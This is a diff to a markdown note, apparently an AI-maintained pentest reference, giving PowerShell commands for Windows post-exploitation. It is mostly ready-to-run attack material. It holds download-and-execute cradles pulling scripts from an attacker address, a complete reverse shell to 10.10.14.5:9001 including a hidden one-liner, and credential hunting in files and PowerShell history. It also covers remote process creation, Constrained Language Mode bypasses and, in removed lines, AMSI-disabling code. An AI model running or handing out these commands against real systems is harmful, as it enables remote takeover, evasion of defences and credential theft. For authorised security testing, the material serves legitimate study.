@@ -4,10 +4,11 @@
 
 Essential PowerShell reference for Windows post-exploitation, enumeration, and lateral movement. PowerShell provides deep OS access, .NET interop, and WMI/COM integration — making it the most capable LOTL scripting environment on Windows.
 
-**Version check:** `$PSVersionTable.PSVersion` — PS5.1 ships with Win10/Server 2019. PS7 is opt-in.
+**Version check:** `$PSVersionTable.PSVersion` — Windows PowerShell 5.1 (`powershell.exe`) ships with Windows 10/11 and Server 2016 onward. PowerShell 7 (`pwsh.exe`) is a separate install, and also runs on Linux and macOS.
 
 > [!note]
 > PS5.1 is the baseline for compatibility. Operators like `??` (null coalescing), `&&`, `||` and ternary `? :` are PS7+ only. Always test payloads against PS5.1 unless you've confirmed the target has PS7.
+> It goes both ways: PS7 has no `Get-WmiObject` or `Invoke-WmiMethod`. The CIM commands work in both versions on Windows.
 
 ---
 
@@ -18,9 +19,12 @@ Essential PowerShell reference for Windows post-exploitation, enumeration, and l
 powershell -ExecutionPolicy Bypass -File script.ps1
 
 # From within a PS session
-Set-ExecutionPolicy Bypass -Scope Process -Force
+Set-ExecutionPolicy Bypass -Scope Process -Force     # fails if Group Policy sets the policy; use IEX below
 
-# Encoded command (avoids ExecutionPolicy + most logging)
+# See which scope is deciding
+Get-ExecutionPolicy -List
+
+# Encoded command: solves quoting problems. It does not hide anything: event 4104 records the decoded script
 powershell -EncodedCommand <base64>
 
 # Wrap inline script
@@ -32,18 +36,9 @@ IEX (Get-Content .\script.ps1 -Raw)
 
 ---
 
-## AMSI Bypass (In-Memory)
+## When AMSI Blocks a Script
 
-```powershell
-# Classic patch (PS5.1 — may be patched in EDR)
-[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
-
-# Alternative via amsiContext field
-$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
-$b=$a.GetField('amsiContext',[Reflection.BindingFlags]'NonPublic,Static')
-$c=$b.GetValue($null)
-[Runtime.InteropServices.Marshal]::WriteInt32([IntPtr]($c.ToInt64()+0x10),0)
-```
+`This script contains malicious content and has been blocked` means AMSI passed the script to the antivirus and it matched. Confirm that with the client's defender logs before anything else, because the detection is itself a result worth reporting. Technique notes are in [[Techniques/AV & EDR Evasion|AV & EDR Evasion]].
 
 ---
 
@@ -51,19 +46,31 @@ $c=$b.GetValue($null)
 
 ```powershell
 # Basic download + exec
-IEX (New-Object Net.WebClient).DownloadString('http://10.10.14.5:8000/script.ps1')
+IEX (New-Object Net.WebClient).DownloadString('http://10.10.14.5:8001/script.ps1')
 
 # Download to disk
-(New-Object Net.WebClient).DownloadFile('http://10.10.14.5:8000/tool.exe','C:\Temp\tool.exe')
+(New-Object Net.WebClient).DownloadFile('http://10.10.14.5:8001/tool.exe','C:\Temp\tool.exe')
 
-# Invoke-WebRequest
-IWR -Uri 'http://10.10.14.5:8000/script.ps1' | IEX
-IWR -Uri 'http://10.10.14.5:8000/tool.exe' -OutFile 'C:\Temp\tool.exe'
+# Invoke-WebRequest (always add -UseBasicParsing on 5.1, see below)
+IWR -UseBasicParsing 'http://10.10.14.5:8001/script.ps1' | IEX
+IWR -UseBasicParsing 'http://10.10.14.5:8001/tool.exe' -OutFile 'C:\Temp\tool.exe'
+
+# Invoke-RestMethod returns the text directly
+IRM 'http://10.10.14.5:8001/script.ps1' | IEX
 
 # With default proxy credentials (useful in corp environments)
-(New-Object Net.WebClient).Proxy.Credentials = [Net.CredentialCache]::DefaultNetworkCredentials
-IEX (New-Object Net.WebClient).DownloadString('http://10.10.14.5:8000/script.ps1')
+# Keep ONE client in a variable: each New-Object is a new client with no settings
+$wc = New-Object Net.WebClient
+$wc.Proxy = [Net.WebRequest]::GetSystemWebProxy()
+$wc.Proxy.Credentials = [Net.CredentialCache]::DefaultNetworkCredentials
+IEX $wc.DownloadString('http://10.10.14.5:8001/script.ps1')
 ```
+
+| Error | Fix |
+|---|---|
+| `Internet Explorer engine is not available`, or 5.1 stops to ask about script execution risk | Add `-UseBasicParsing` |
+| `Could not create SSL/TLS secure channel` | `[Net.ServicePointManager]::SecurityProtocol = 'Tls12'` first |
+| Self-signed certificate rejected | PS7: `-SkipCertificateCheck`. On 5.1, serve over HTTP or use a trusted certificate |
 
 ---
 
@@ -86,8 +93,14 @@ $b64 = "<base64string>"
 # Decode string (Unicode)
 [System.Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($b64))
 
+```
+
+```bash
+# Linux: build an -EncodedCommand value (UTF-16LE, not UTF-8)
+printf '%s' 'whoami /all' | iconv -t UTF-16LE | base64 -w 0; echo
+
 # Linux: base64 encode a file for PS transfer
-cat file.exe | base64 -w 0; echo
+base64 -w 0 file.exe; echo
 ```
 
 ---
@@ -102,8 +115,8 @@ gc C:\file.txt                              # alias
 # Read as bytes
 [IO.File]::ReadAllBytes("C:\file.exe")
 
-# Write string to file
-"content" | Out-File C:\file.txt
+# Write string to file. On 5.1, Out-File and > write UTF-16, which breaks most Linux tools
+"content" | Out-File C:\file.txt -Encoding ascii
 Set-Content C:\file.txt "content"
 
 # Write bytes to file
@@ -118,7 +131,9 @@ Move-Item src dst
 Remove-Item C:\Temp\file.exe -Force
 
 # Recursive search for string in files
-Select-String -Path C:\Users\* -Pattern "password" -Recurse -ErrorAction SilentlyContinue
+# (Select-String has no -Recurse, so Get-ChildItem does the walking)
+Get-ChildItem C:\Users -Recurse -File -Include *.txt,*.ini,*.config,*.xml,*.ps1 -ErrorAction SilentlyContinue |
+  Select-String -Pattern "password" -List -ErrorAction SilentlyContinue | Select Path,LineNumber,Line
 
 # Find files by name
 Get-ChildItem -Recurse C:\Users -Filter "*.kdbx" -ErrorAction SilentlyContinue
@@ -130,7 +145,8 @@ Get-ChildItem -Recurse C:\ -Include "web.config","appsettings.json" -ErrorAction
 ## Enumeration One-Liners
 
 ```powershell
-# Current user + is admin
+# Current user + is admin. False can also mean "admin, but not elevated": check whoami /groups for the
+# Administrators group marked "used for deny only"
 whoami /all
 ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]"Administrator")
 
@@ -148,8 +164,10 @@ Get-WmiObject Win32_Service | Where-Object {$_.PathName -notlike "*system32*"} |
 # Scheduled tasks (non-Microsoft)
 Get-ScheduledTask | Where-Object {$_.TaskPath -notlike "\Microsoft*"} | Select TaskName,TaskPath,State
 
-# Installed software
-Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* | Select DisplayName,DisplayVersion | Sort DisplayName
+# Installed software (64-bit, 32-bit and per-user)
+Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*,
+  HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*,
+  HKCU:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* -ErrorAction SilentlyContinue | Select DisplayName,DisplayVersion | Sort DisplayName
 
 # Network connections
 Get-NetTCPConnection | Where-Object {$_.State -eq "Established"} | Select LocalAddress,LocalPort,RemoteAddress,RemotePort
@@ -183,9 +201,12 @@ $cred = Get-Credential
 $password = ConvertTo-SecureString "PlainTextPass" -AsPlainText -Force
 $cred = New-Object System.Management.Automation.PSCredential ("domain\user", $password)
 
-# Extract plain text from PSCredential SecureString
+# Extract plain text from a PSCredential
+$cred.GetNetworkCredential().Password
+
+# From a SecureString on its own (use PtrToStringBSTR: the Auto version returns one character on Linux)
 $BSTR = [System.Runtime.InteropServices.Marshal]::SecureStringToBSTR($cred.Password)
-[System.Runtime.InteropServices.Marshal]::PtrToStringAuto($BSTR)
+[System.Runtime.InteropServices.Marshal]::PtrToStringBSTR($BSTR)
 
 # Credential Manager — list stored creds
 cmdkey /list
@@ -195,7 +216,7 @@ $cred = Import-CliXml -Path C:\cred.xml
 
 # PowerShell history file — common cred leak location
 Get-Content (Get-PSReadlineOption).HistorySavePath
-cat C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+Get-Content C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 ```
 
 ---
@@ -204,7 +225,7 @@ cat C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHo
 
 ```powershell
 # TCP reverse shell (no external deps)
-$client = New-Object System.Net.Sockets.TCPClient("10.10.14.5",4444)
+$client = New-Object System.Net.Sockets.TCPClient("10.10.14.5",9001)
 $stream = $client.GetStream()
 [byte[]]$bytes = 0..65535|%{0}
 while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){
@@ -217,8 +238,9 @@ while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){
 }
 $client.Close()
 
-# One-liner (common cradle pattern)
-powershell -nop -W hidden -noni -ep bypass -c "$client=New-Object System.Net.Sockets.TCPClient('10.10.14.5',4444);$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{0};while(($i=$stream.Read($bytes,0,$bytes.Length))-ne 0){$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1|Out-String);$sendback2=$sendback+'PS '+(pwd).Path+'> ';$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+# One-liner. Paste it into cmd.exe. Inside PowerShell the double quotes make $client, $stream and the rest
+# expand to nothing first, so there use single quotes outside or -EncodedCommand
+powershell -nop -W hidden -noni -ep bypass -c "$client=New-Object System.Net.Sockets.TCPClient('10.10.14.5',9001);$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{0};while(($i=$stream.Read($bytes,0,$bytes.Length))-ne 0){$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1|Out-String);$sendback2=$sendback+'PS '+(pwd).Path+'> ';$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
 
 ---
@@ -239,8 +261,15 @@ Get-Content \\TARGET\C$\Temp\out.txt
 
 # CIM (modern WMI, same data)
 Get-CimInstance -ClassName Win32_ComputerSystem
-Get-CimInstance -ComputerName TARGET -ClassName Win32_Process -Credential $cred
-Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine="calc.exe"} -ComputerName TARGET -Credential $cred
+
+# CIM commands have no -Credential parameter: open a session first (uses WinRM, 5985/5986)
+$cs = New-CimSession -ComputerName TARGET -Credential $cred
+Get-CimInstance -CimSession $cs -ClassName Win32_Process
+Invoke-CimMethod -CimSession $cs -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine="cmd.exe /c whoami > C:\Temp\out.txt"}
+Remove-CimSession $cs
+
+# WinRM closed but RPC (135) open? Make the session over DCOM, as Get-WmiObject does
+$cs = New-CimSession -ComputerName TARGET -Credential $cred -SessionOption (New-CimSessionOption -Protocol Dcom)
 ```
 
 ---
@@ -262,8 +291,14 @@ $s = New-PSSession -ComputerName TARGET -Credential $cred
 Invoke-Command -Session $s -ScriptBlock { ipconfig }
 Remove-PSSession $s
 
-# DoubleHop issue — use CredSSP or explicit credential passing
-# CredSSP (must be enabled on both ends):
+# Double hop: from TARGET you get "access denied" on a third machine, because your credentials stay behind.
+# Simplest fix: pass them again inside the session
+Invoke-Command -ComputerName TARGET -Credential $cred -ScriptBlock {
+    Invoke-Command -ComputerName THIRD -Credential $using:cred -ScriptBlock { hostname }
+}
+
+# CredSSP also works but leaves reusable credentials in memory on TARGET, and changes settings on both ends.
+# Get agreement first, and undo it with Disable-WSManCredSSP
 Enable-WSManCredSSP -Role Client -DelegateComputer TARGET
 Invoke-Command -ComputerName TARGET -Authentication CredSSP -Credential $cred -ScriptBlock {...}
 ```
@@ -279,14 +314,14 @@ $ExecutionContext.SessionState.LanguageMode
 # ConstrainedLanguage = CLM active (AppLocker/WDAC policy)
 
 # CLM bypasses
-# 1. PS v2 downgrade (if PS2 is installed)
+# 1. PS v2 downgrade (needs the PS2 feature and .NET 3.5; removed from Windows 11 24H2 and Server 2025)
 powershell -version 2 -nop -ep bypass -c "IEX..."
 
 # 2. Find writable dirs in AppLocker trusted paths
 # (C:\Windows\Tasks, user-writable trusted dirs)
 
 # 3. Use alternate .NET execution hosts
-# InstallUtil, regasm, regsvcs, msbuild, csc.exe
+# InstallUtil, regasm, regsvcs, msbuild, csc.exe (what each one needs: see the CSharp note)
 ```
 
 ---
@@ -303,7 +338,7 @@ Get-ItemProperty HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ModuleLogg
 # Check Transcription (writes full session transcript to file)
 Get-ItemProperty HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\Transcription -ErrorAction SilentlyContinue
 
-# Common evasion flags
+# Common launch flags (none of these stop logging)
 powershell -nop -W hidden -noni -ep bypass -c "..."
 # -nop        NoProfile — skip profile scripts (profiles can log/alert)
 # -W hidden   WindowStyle Hidden — no visible window
@@ -320,20 +355,28 @@ powershell -nop -W hidden -noni -ep bypass -c "..."
 | `iex` | `Invoke-Expression` |
 | `iwr` | `Invoke-WebRequest` |
 | `gc` | `Get-Content` |
-| `sc` | `Set-Content` |
+| `sc` | `Set-Content` (5.1 only; in cmd and PS7 `sc` is the service tool) |
 | `ls` / `dir` | `Get-ChildItem` |
 | `ps` | `Get-Process` |
 | `kill` | `Stop-Process` |
-| `gwmi` | `Get-WmiObject` |
+| `irm` | `Invoke-RestMethod` |
+| `gwmi` | `Get-WmiObject` (5.1 only) |
+| `gcim` | `Get-CimInstance` |
 | `icm` | `Invoke-Command` |
-| `epss` | `Enter-PSSession` |
+| `etsn` | `Enter-PSSession` |
+
+> On Linux and macOS, `ls`, `ps`, `kill` and `cat` run the system commands, not the PowerShell ones.
 
 ---
 
-> [!note] **See also** — sibling note, same tool from the **interactive-shell / terminal-toolkit** angle (multi-category placement, per DECISIONS D1): [[Tools/Command Shell/Powershell|Tools/Command Shell/PowerShell]] (invocation flags, WinRM remoting, PSReadLine history loot, Constrained Language Mode, detection footprint).
+> [!note] **Lab-checked 2026-12-22** (PowerShell 7.6 on Kali, against a local web server)
+> - **Run:** cradles, encoded commands (PowerShell and Linux versions match), file search, credential decoding, proxy setup, aliases, and the multi-line reverse shell over loopback.
+> - **UNTESTED-WINDOWS:** everything specific to 5.1, enumeration, WMI/CIM, remoting, execution policy, logging keys and Constrained Language Mode.
+
+> [!note] **See also** — sibling note, same tool from the **interactive-shell / terminal-toolkit** angle (multi-category placement, per DECISIONS D1): [[Tools/Command Shell/Powershell|Tools/Command Shell/PowerShell]] (invocation flags, WinRM remoting, PSReadLine history loot, Constrained Language Mode, detection footprint). [[CSharp]] covers loading .NET assemblies from PowerShell.
 
 ---
 
 *Created: 2026-03-13*
-*Updated: 2026-09-28*
-*Model: claude-sonnet-4-6*
+*Updated: 2026-12-22*
+*Model: claude-opus-5-6*
